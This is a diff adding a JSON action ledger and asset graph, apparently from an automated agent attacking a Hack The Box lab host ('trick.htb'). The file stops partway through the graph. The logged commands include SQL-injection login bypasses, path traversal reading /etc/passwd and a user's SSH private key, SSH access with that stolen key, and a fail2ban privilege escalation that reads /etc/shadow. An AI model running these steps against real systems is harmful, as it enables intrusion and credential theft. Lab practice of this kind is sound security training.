@@ -1,0 +1,1797 @@
+{
+  "action_ledger": {
+    "03a4d309b69b176acd54a7a68fa5a823": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs11.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:40:52.280340+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "04ebf3973e2f1a822260b1a2ff706c49": {
+      "params": {
+        "command": "bash -c 'find /home/kali /opt /usr/local -maxdepth 4 \\( -iname \"*roe*\" -o -iname \"*asset_graph*\" \\) 2>/dev/null | head -20'"
+      },
+      "target": "bash",
+      "timestamp": "2026-12-12T10:50:02.467137+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "09936b19db6f3da35de022e1609f5268": {
+      "params": {
+        "command": "bash -c 'curl -sS --max-time 8 http://10.129.79.12/ -o /home/kali/ctf/10.129.79.12/root.html && wc -c /home/kali/ctf/10.129.79.12/root.html'"
+      },
+      "target": "http://10.129.79.12/",
+      "timestamp": "2026-12-12T10:46:31.286681+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "09f51754d4945a5db9c8bb6c24729c6c": {
+      "params": {
+        "additional_args": "-t 10 --timeout 20s --no-error --append-domain",
+        "mode": "vhost",
+        "url": "http://trick.htb",
+        "wordlist": "/home/kali/htb.txt"
+      },
+      "target": "http://trick.htb",
+      "timestamp": "2026-12-12T11:06:16.974154+00:00",
+      "tool": "gobuster",
+      "turn": null
+    },
+    "0f33704b8f8c3e97b0f0edb26442be3e": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 300 GET /ajax.php GET /ajax.php?action=save_employee GET /ajax.php?action=delete_employee POST /ajax.php?action=login:username=admin&password=admin POST /ajax.php?action=login:username=admin%27+OR+1%3D1--+-&password=x POST /ajax.php?action=login:username=%27+OR+1%3D1--+-&password=x GET /index.php?page=../../../../../../etc/passwd"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:13:27.700532+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "110519592cbeabda2bc8a01de8f87c85": {
+      "params": {
+        "command": "bash -c 'for p in 21 22 80 443 445 3000 3306 5000 8080 8888; do timeout 2 bash -c \"echo >/dev/tcp/10.129.79.12/$p\" 2>/dev/null && echo OPEN:$p; done; echo probe-done'"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T10:45:49.685045+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "1458bd5833f06ed83d1382b6677d3c44": {
+      "params": {
+        "command": "bash -c 'for h in intranet admin portal dev staging git api app mail web dashboard news internal staff corp htb; do s=$(curl -sS -o /dev/null -w %{size_download} --max-time 8 -H \"Host: $h.htb\" http://10.129.79.12/); echo \"$h.htb -> $s\"; done'"
+      },
+      "target": "http://10.129.79.12/);",
+      "timestamp": "2026-12-12T10:50:04.388616+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "1bc6b43db65191da5ae0536fd5618a68": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/ssh_key.py \"id; hostname; uname -a; ls -la /home/michael; ls -la /home/michael/.ssh 2>&1; sudo -n -l 2>&1 | head -20\""
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:57:33.155172+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "26f86ed281aa224b25020a253fdef49f": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt --start 1875 --end 3125 --max-seconds 150 --reconnects 25"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:04:54.520073+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "27169c081f26717377c8ec9c48eae16d": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/ssh_key.py \"cat /home/michael/user.txt; echo ---; ls -la /etc/fail2ban/ 2>&1 | head -15; ls -la /etc/fail2ban/action.d/ 2>&1 | head -25; echo ---WRITABLE---; find /etc/fail2ban -writable 2>/dev/null\""
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:59:57.462303+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "2c36dbbb7dc0d7e62548d33320668a54": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/ssh_key.py \"/tmp/.rootbash -p -c 'id; echo ---; cat /root/root.txt; echo ---; head -3 /etc/shadow; echo ---; cat /etc/passwd | tail -3'\""
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T12:17:21.339011+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "31115f05928a806979c204803ace1803": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 200 /home/kali/ctf/10.129.79.12/specs5.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:24:30.378284+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "3250ce1c3632d3fc8477d2d9f023aa53": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 120 /home/kali/ctf/10.129.79.12/specs2.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:20:40.327615+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "375c5044ca9f2c6c58c2537ad8b6bdfe": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/sqli_extract.py 10.129.79.12 preprod-payroll.trick.htb 2F7661722F7777772F706179726F6C6C2F64625F636F6E6E6563742E706870 --start 1 --len 320 --max-seconds 160 --outfile /home/kali/ctf/10.129.79.12/db_connect.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:37:14.053558+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "37f96da4f2cc7b61138ab3d643455af9": {
+      "params": {
+        "command": "bash -c 'for p in 22 80; do timeout 6 bash -c \"echo >/dev/tcp/10.129.79.12/$p\" 2>/dev/null && echo CONNECT_OK:$p || echo CONNECT_FAIL:$p; done'"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T10:52:55.229986+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "39c00761e2a20e717659d1421b751f5f": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs12.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:41:36.816362+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "42a45ee34e503c3d66b824fdd006daf7": {
+      "params": {
+        "command": "mkdir -p /home/kali/ctf/10.129.79.12"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T10:29:02.895304+00:00",
+      "tool": "mkdir",
+      "turn": null
+    },
+    "465e7035af1ba799240dfc880b44e61d": {
+      "params": {
+        "command": "bash -c 'curl -sS -o /tmp/trick_root.html -D /tmp/trick_headers.txt -w \"code:%{http_code} size:%{size_download}\\n\" --max-time 10 http://trick.htb/ ; head -20 /tmp/trick_headers.txt'"
+      },
+      "target": "http://trick.htb/",
+      "timestamp": "2026-12-12T11:05:41.806286+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "47f9f1ca3d480d9de29d77b5dff5e96f": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 /index.php?page=about.html /index.php?page=....//....//....//....//....//....//etc/passwd /index.php?page=./services.html /index.php?page=services"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:51:56.017526+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "4a6c2e8ad2329e8b53851d6bf4c05dac": {
+      "params": {
+        "command": "bash -c 'for path in robots.txt sitemap.xml docs openapi.json swagger.json .git/HEAD readme.html admin console server-status .htaccess; do code=$(curl -sS -o /dev/null -w %{http_code} --max-time 5 http://10.129.79.12/$path); echo $code /$path; done'"
+      },
+      "target": "http://10.129.79.12/$path);",
+      "timestamp": "2026-12-12T10:47:04.365525+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "5034409b8b7cabbd631539b60353bcb0": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/sqli_extract.py 10.129.79.12 preprod-payroll.trick.htb 2F7661722F7777772F6D61726B65742F696E6465782E706870 --start 1 --len 380 --max-seconds 155 --outfile /home/kali/ctf/10.129.79.12/market_index.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:53:21.970730+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "63783834ac51b9a21c8c50737d93d209": {
+      "params": {
+        "command": "bash -c 'ls /home/kali/GraphHound/ /home/kali/GraphHound/script/ 2>/dev/null | head -40'"
+      },
+      "target": "bash",
+      "timestamp": "2026-12-12T10:52:01.677720+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "6b79a140bb38c501c22de24ee1f4d481": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 /index.php?page=services.html /index.php?page=../../../../../../etc/passwd /index.php?page=/etc/passwd /index.php?page=../payroll/index.php"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:49:31.504763+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "706a70f7ac963d75420394ac9eebf68f": {
+      "params": {
+        "command": "bash -c 'exec 3<>/dev/tcp/10.129.79.12/22 && timeout 4 head -c 120 <&3; echo; exec 3<&-'"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T10:46:11.056110+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "75dcd6402269bcc127ed29eaca8b7740": {
+      "params": {
+        "command": "bash -c 'echo ===TRAVERSAL_ERRORS===; grep -o \"Notice[^<]*\\|Warning[^<]*\\|Fatal[^<]*\" \"/home/kali/ctf/10.129.79.12/payroll/GET__index.php_page_.._.._.._.._.._.._etc_passwd.body\" | head -10; echo ===HOME_DIFF===; grep -o \"Notice[^<]*\\|Warning[^<]*\" \"/home/kali/ctf/10.129.79.12/payroll/GET__index.php_page_home.body\" | head -10; echo ===VIEW_EMP===; cat \"/home/kali/ctf/10.129.79.12/payroll/GET__view_employee.php_id_9.body\" | head -60'"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:25:46.041783+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "76a01ef7fab18a7f5e40b8e6e1b17b69": {
+      "params": {
+        "command": "bash -c 'curl -sS -o /dev/null -w \"gobUA:%{http_code} %{time_total}s\\n\" --max-time 10 -A gobuster/3.8.2 http://10.129.79.12/ ; curl -sS -o /dev/null -w \"defUA:%{http_code} %{time_total}s\\n\" --max-time 10 http://10.129.79.12/'"
+      },
+      "target": "http://10.129.79.12/",
+      "timestamp": "2026-12-12T10:49:07.558218+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "7719ee28707b907fe2e21498d39e437a": {
+      "params": {
+        "command": "bash -c 'for path in robots.txt sitemap.xml .git/HEAD docs admin readme.html server-status; do code=$(curl -sS -o /dev/null -w %{http_code} --max-time 8 http://preprod-payroll.trick.htb/$path); echo $code /$path; done'"
+      },
+      "target": "http://preprod-payroll.trick.htb/$path);",
+      "timestamp": "2026-12-12T11:08:40.364738+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "7aa1ac7fca9383f45b0cc2db6b7bccc4": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/namelist.txt --start 0 --end 600 --max-seconds 150"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T10:54:51.634346+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "7d7aee452ca520d8b609f6573ae2d954": {
+      "params": {
+        "command": "bash -c 'exec 3<>/dev/tcp/10.129.79.12/22; IFS= read -r -t 5 banner <&3; echo \"BANNER: $banner\"; exec 3<&-'"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T10:47:04.518053+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "82a139e147b579afc30dd47eb848e5a9": {
+      "params": {
+        "command": "bash -c \"ssh -V 2>&1; python3 -c 'import paramiko' 2>&1; python3 -c 'import pexpect' 2>&1\""
+      },
+      "target": "bash",
+      "timestamp": "2026-12-12T11:48:41.802013+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "8733d958c51d31d1a14c1b938b948767": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 150 /home/kali/ctf/10.129.79.12/specs1.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:18:24.206543+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "874d7f3de95dbb0f3545ff0680009d68": {
+      "params": {
+        "command": "bash -c 'ls /usr/share/wordlists/seclists/Discovery/DNS/ | head -30'"
+      },
+      "target": "bash",
+      "timestamp": "2026-12-12T10:47:22.804535+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "880d90841889eb8e3fb674d594a84f67": {
+      "params": {
+        "command": "bash -c 'cd /home/kali/ctf/10.129.79.12/payroll && diff <(cat GET__index.php_page_home.body) <(cat \"GET__index.php_page_.._.._.._.._.._.._etc_passwd.body\") | head -40'"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:26:21.390182+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "882adcf194dd26dd4d5194d4ca908779": {
+      "params": {
+        "command": "python3 -c \"import shutil,glob; src=glob.glob('/home/kali/ctf/10.129.79.12/market/*id_rsa.body')[0]; shutil.copy(src,'/home/kali/ctf/10.129.79.12/michael_id_rsa'); print(open('/home/kali/ctf/10.129.79.12/michael_id_rsa').read()[:60])\""
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:56:57.931474+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "8b566a8d57db713dae408499c5abe924": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 /index.php?page=....//....//....//....//home/michael/.bash_history /index.php?page=....//....//....//....//home/michael/.ssh/id_rsa /index.php?page=....//....//....//....//home/michael/.ssh/authorized_keys /index.php?page=....//....//....//....//var/mail/michael /index.php?page=....//....//....//....//etc/bind/db.trick.htb /index.php?page=....//....//....//....//etc/ssh/sshd_config /index.php?page=....//....//....//....//etc/nginx/sites-enabled/default /index.php?page=....//....//....//....//var/www/payroll/admin_class.php"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:55:59.659619+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "8f85aafe8df312532cb6a11ea9578d39": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/nginx_hunt.py"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:45:36.028276+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "9808b6664748214806f6816dfa64f5be": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/fail2ban_pwn.py"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T12:05:00.634676+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "9e2b733edfc72e95cc9140af83131a55": {
+      "params": {
+        "command": "bash -c 'ls /usr/share/wordlists/ /usr/share/wordlists/dirb/ /usr/share/wordlists/seclists/ 2>/dev/null | head -60'"
+      },
+      "target": "bash",
+      "timestamp": "2026-12-12T10:47:03.202497+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "aac71e3026bcf93f40bddf70799fa984": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/ssh_try.py michael TrulyImpossiblePasswordLmao123 SuperGucciRainbowCake"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:49:39.308156+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "ab3c9de219f8f395e5ba2fe3c0a6612a": {
+      "params": {
+        "command": "bash -c 'curl -sS -o /dev/null -w \"req1:%{http_code}/%{time_total}s\\n\" --max-time 8 http://10.129.79.12/ -o /dev/null -w \"req2:%{http_code}/%{time_total}s\\n\" --max-time 8 http://10.129.79.12/css/styles.css -o /dev/null -w \"req3:%{http_code}/%{time_total}s\\n\" --max-time 8 http://10.129.79.12/js/scripts.js'"
+      },
+      "target": "http://10.129.79.12/",
+      "timestamp": "2026-12-12T10:52:58.772766+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "ac29b83b1eb0ba95352cd2e6ad980ffa": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 400 /home/kali/ctf/10.129.79.12/specs4.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:21:54.950470+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "acb341f9c91e68213af6b2deefb56c4e": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs8.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:32:15.583327+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "ad47ed41024f84f3da113fc5a8b7ea0b": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs7.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:29:32.068120+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "af7a18f8f824b7acad98ff46a7b3be33": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 300 /home/kali/ctf/10.129.79.12/specs6.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:28:26.112063+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "b1e3e37ef2b6df68d698a5536fee4a31": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt --start 0 --end 2500 --max-seconds 150"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:00:54.235378+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "b2838700a3e235eea660aef3ccab0c65": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 /index.php?page=....//....//....//....//tmp/.rootbash"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T12:17:00.932618+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "b4d2b858035601b019789690d1b43c4b": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/namelist.txt --start 600 --end 1720 --max-seconds 150"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T10:57:37.849187+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "b7b3d39a7b3e94945bb29a4a09396d2c": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/cleanup_target.py"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T12:19:41.506488+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "c04ad876fe11541d700db83268c26251": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-marketing.trick.htb /home/kali/ctf/10.129.79.12/market 100 / /robots.txt /index.php"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:48:19.822210+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "c40f15e5fc0a352ecab4152a532b7d3a": {
+      "params": {
+        "command": "bash -c 'grep -i trick /etc/hosts; echo ---; wc -l /home/kali/htb.txt; head -20 /home/kali/htb.txt'"
+      },
+      "target": "bash",
+      "timestamp": "2026-12-12T11:05:41.649973+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "c6d62433e989fcbe7fc96abae77b3c67": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/namelist.txt --start 1459 --end 1720 --max-seconds 150"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T10:58:09.928250+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "c9f92bbf21dff5b03b0021fa35f19667": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/f2b_v2.py"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T12:12:15.057100+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "d1b9626fab3a8741f472b3db3d734192": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 150 /home/kali/ctf/10.129.79.12/specs3.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:21:19.781858+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "d41391a301b059c9781ba14c3672ab2a": {
+      "params": {
+        "command": "bash -c 'curl -sS -i --max-time 8 http://10.129.79.12/ -o /tmp/root_headers.txt -D /tmp/root_headers.txt -w HTTPCODE:%{http_code} SIZE:%{size_download} REDIR:%{redirect_url}; echo; head -c 400 /tmp/root_headers.txt'"
+      },
+      "target": "http://10.129.79.12/",
+      "timestamp": "2026-12-12T10:46:11.261317+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "d90e00e28439dad2bbd4c70b21b10f8e": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/f2b_debug.py"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T12:07:50.257005+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "dbb2f1f434b6e9bfeae89e6d40a06ec9": {
+      "params": {
+        "command": "bash -c 'python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 200 \"POST /ajax.php?action=login:username=admin&password=admin\" \"POST /ajax.php?action=login:username=admin%27+OR+1%3D1--+-&password=x\" \"GET /ajax.php?action=delete_employee&id=99999\" \"GET /index.php?page=home\"; echo ===TRAVERSAL===; cat \"/home/kali/ctf/10.129.79.12/payroll/GET__index.php_page_.._.._.._.._.._.._etc_passwd.body\" | head -30'"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:16:46.576287+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "e0fe43060bc36b8f91d760e268007fdb": {
+      "params": {
+        "command": "bash -c 'curl -sS -o /tmp/vh_test.html -w \"HOST:test code:%{http_code} size:%{size_download}\\n\" --max-time 10 -H \"Host: test\" http://10.129.79.12/ ; head -c 300 /tmp/vh_test.html'"
+      },
+      "target": "http://10.129.79.12/",
+      "timestamp": "2026-12-12T10:49:07.712711+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "e632f26367c9ec4f2b4c69a1ae3a429f": {
+      "params": {
+        "command": "bash -c 'ss -tlnp 2>/dev/null | head -25'"
+      },
+      "target": "bash",
+      "timestamp": "2026-12-12T10:50:02.306767+00:00",
+      "tool": "bash",
+      "turn": null
+    },
+    "edece82584f5e46bdec09e461a31d11f": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/probe.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 140 60 /home/kali/ctf/10.129.79.12/specs10.txt"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:40:10.958324+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "f08c1e93839a7400c531bdcc5522d162": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/ssh_key.py \"cat /etc/fail2ban/jail.d/defaults-debian.conf; echo ---; grep -n 'banaction\\|^action\\|action_mw\\|actionstart' /etc/fail2ban/jail.conf | head -15; echo ---; ls /etc/fail2ban/action.d/ | grep -v '.py' | tail -25\""
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T12:08:21.998537+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "f578bd05a21c7dd6248806083a1fb123": {
+      "params": {
+        "additional_args": "-t 10 --timeout 20s --no-error",
+        "mode": "vhost",
+        "url": "http://trick.htb",
+        "wordlist": "/home/kali/htb.txt"
+      },
+      "target": "http://trick.htb",
+      "timestamp": "2026-12-12T11:06:07.413813+00:00",
+      "tool": "gobuster",
+      "turn": null
+    },
+    "f949e7192a8d74601f0f5022d7b731f6": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/grab.py 10.129.79.12 preprod-payroll.trick.htb /home/kali/ctf/10.129.79.12/payroll 100 / /login.php /robots.txt /index.php"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:09:19.194725+00:00",
+      "tool": "python3",
+      "turn": null
+    },
+    "fc2c23c4bfd0b143925a800a80d90875": {
+      "params": {
+        "command": "python3 /home/kali/ctf/10.129.79.12/vhsweep.py 10.129.79.12 /usr/share/wordlists/seclists/Discovery/DNS/subdomains-top1million-5000.txt --start 625 --end 1875 --max-seconds 150 --reconnects 25"
+      },
+      "target": "10.129.79.12",
+      "timestamp": "2026-12-12T11:02:14.856784+00:00",
+      "tool": "python3",
+      "turn": null
+    }
+  },
+  "graph": {
+    "directed": true,
+    "edges": [
+      {
+        "created_at": "2026-12-12T10:45:49.684875+00:00",
+        "key": "HAS_PORT",
+        "relation": "HAS_PORT",
+        "source": "host:10.129.79.12",
+        "target": "port:10.129.79.12:22:tcp"
+      },
+      {
+        "created_at": "2026-12-12T10:45:49.684905+00:00",
+        "key": "HAS_PORT",
+        "relation": "HAS_PORT",
+        "source": "host:10.129.79.12",
+        "target": "port:10.129.79.12:80:tcp"
+      },
+      {
+        "created_at": "2026-12-12T10:46:11.260945+00:00",
+        "key": "RUNS_SERVICE",
+        "relation": "RUNS_SERVICE",
+        "source": "port:10.129.79.12:80:tcp",
+        "target": "service:http://10.129.79.12"
+      },
+      {
+        "created_at": "2026-12-12T10:46:11.260975+00:00",
+        "key": "EXPOSES_ENDPOINT",
+        "relation": "EXPOSES_ENDPOINT",
+        "source": "service:http://10.129.79.12",
+        "target": "endpoint:http://10.129.79.12/"
+      },
+      {
+        "created_at": "2026-12-12T10:47:04.365125+00:00",
+        "key": "EXPOSES_ENDPOINT",
+        "relation": "EXPOSES_ENDPOINT",
+        "source": "service:http://10.129.79.12",
+        "target": "endpoint:http://10.129.79.12/$path"
+      },
+      {
+        "created_at": "2026-12-12T10:52:58.772394+00:00",
+        "key": "EXPOSES_ENDPOINT",
+        "relation": "EXPOSES_ENDPOINT",
+        "source": "service:http://10.129.79.12",
+        "target": "endpoint:http://10.129.79.12/css/styles.css"
+      },
+      {
+        "created_at": "2026-12-12T10:52:58.772441+00:00",
+        "key": "EXPOSES_ENDPOINT",
+        "relation": "EXPOSES_ENDPOINT",
+        "source": "service:http://10.129.79.12",
+        "target": "endpoint:http://10.129.79.12/js/scripts.js"
+      },
+      {
+        "created_at": "2026-12-12T11:05:41.805690+00:00",
+        "key": "HAS_PORT",
+        "relation": "HAS_PORT",
+        "source": "host:trick.htb",
+        "target": "port:trick.htb:80:tcp"
+      },
+      {
+        "created_at": "2026-12-12T11:05:41.805705+00:00",
+        "key": "RUNS_SERVICE",
+        "relation": "RUNS_SERVICE",
+        "source": "port:trick.htb:80:tcp",
+        "target": "service:http://trick.htb"
+      },
+      {
+        "created_at": "2026-12-12T11:05:41.805735+00:00",
+        "key": "EXPOSES_ENDPOINT",
+        "relation": "EXPOSES_ENDPOINT",
+        "source": "service:http://trick.htb",
+        "target": "endpoint:http://trick.htb/"
+      },
+      {
+        "created_at": "2026-12-12T11:06:16.973915+00:00",
+        "key": "EXPOSES_ENDPOINT",
+        "relation": "EXPOSES_ENDPOINT",
+        "source": "service:http://trick.htb",
+        "target": "endpoint:http://trick.htb/preprod-payroll.trick.htb"
+      },
+      {
+        "created_at": "2026-12-12T11:07:51.098481+00:00",
+        "key": "HAS_PORT",
+        "relation": "HAS_PORT",
+        "source": "host:preprod-payroll.trick.htb",
+        "target": "port:preprod-payroll.trick.htb:80:tcp"
+      },
+      {
+        "created_at": "2026-12-12T11:07:51.098496+00:00",
+        "key": "RUNS_SERVICE",
+        "relation": "RUNS_SERVICE",
